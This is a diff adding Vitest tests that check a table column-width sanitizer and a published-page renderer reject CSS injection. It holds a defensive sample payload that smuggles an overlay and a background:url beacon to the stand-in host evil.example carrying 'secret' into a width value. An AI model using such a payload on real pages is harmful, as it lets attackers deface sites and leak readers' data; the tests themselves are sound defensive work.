@@ -1,6 +1,6 @@
 import { describe, expect, it } from "vitest";
 import { collectMediaUrls, sanitizeDoc } from "../ai-page-generation";
-import { safeCssColor } from "../safe-css";
+import { safeColwidth, safeCssColor } from "../safe-css";
 import { renderPubHtml } from "../pub-html";
 
 const BLOB = "https://abc.public.blob.vercel-storage.com/covers/p-1.png";
@@ -38,6 +38,49 @@ describe("textStyle CSS injection", () => {
     expect(html).not.toContain("evil.example");
     expect(html).not.toContain("position:fixed");
     expect(html.toLowerCase()).toContain("color: #22c55e");
+  });
+});
+
+describe("table colwidth CSS injection", () => {
+  const evil = "1px;position:fixed;inset:0;background:url(https://evil.example/c?d=secret);z-index:9;x:";
+  const table = (attrs: unknown) => ({
+    type: "table",
+    content: [
+      {
+        type: "tableRow",
+        content: [{ type: "tableCell", attrs, content: [p({ type: "text", text: "x" })] }],
+      },
+    ],
+  });
+
+  it("safeColwidth keeps positive integers only", () => {
+    expect(safeColwidth([120, 80])).toEqual([120, 80]);
+    expect(safeColwidth([evil])).toBeNull();
+    expect(safeColwidth(["120"])).toBeNull();
+    expect(safeColwidth([1.5])).toBeNull();
+    expect(safeColwidth([-1])).toBeNull();
+    expect(safeColwidth("120")).toBeNull();
+  });
+
+  it("the published renderer never emits injected CSS from colwidth", () => {
+    const { html } = renderPubHtml(doc(table({ colspan: 1, rowspan: 1, colwidth: [evil] })) as never);
+    expect(html).not.toContain("evil.example");
+    expect(html).not.toContain("position:fixed");
+  });
+
+  it("keeps legitimate widths and clamps runaway colspan", () => {
+    const { html } = renderPubHtml(doc(table({ colspan: 1e9, rowspan: 1, colwidth: [140] })) as never);
+    expect(html).toContain("140px");
+    expect(html.length).toBeLessThan(20_000);
+  });
+
+  it("sanitizeDoc (AI/import path) rebuilds cell attrs", () => {
+    const out = sanitizeDoc(doc(table({ colspan: "2", colwidth: [evil], onclick: "x" })), {
+      standardNodesOnly: true,
+      mediaAllowlist: new Set(),
+    })!;
+    const cell = (out.content as any)[0].content[0].content[0]; // eslint-disable-line @typescript-eslint/no-explicit-any
+    expect(cell.attrs).toEqual({ colspan: 2, rowspan: 1, colwidth: null });
   });
 });
 
